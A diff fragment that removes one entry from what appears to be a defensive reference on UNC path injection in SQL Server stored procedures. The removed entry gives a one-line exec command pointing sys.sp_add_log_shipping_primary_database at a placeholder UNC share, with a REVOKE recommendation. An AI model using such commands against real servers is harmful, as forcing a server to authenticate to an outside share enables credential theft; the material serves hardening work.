@@ -63,15 +63,6 @@ Notes: The Public role can't actually execute the RESTORE, but the UNC path is r
 
 Recommendation: Apply MS16-136. No patch available for SQL Server 2008 and prior.
 
-**sys.sp_add_log_shipping_primary_database**
-
-Commands:
-* `exec master.sys.sp_add_log_shipping_primary_database master,'c:\temp','\\server\path'`
-
-Notes: The Public role can't actually setup the primary database for a log shipping configuration, but the UNC path is resolved prior to the authorization check. https://docs.microsoft.com/en-us/sql/relational-databases/system-stored-procedures/sp-add-log-shipping-primary-database-transact-sql
-
-Recommendation: `REVOKE EXECUTE ON sys.sp_add_log_shipping_primary_database TO PUBLIC`
-
 -----------------------------------------------------------------------
 ## UNC Path Injections: Executable by Sysadmin and Other Roles
 
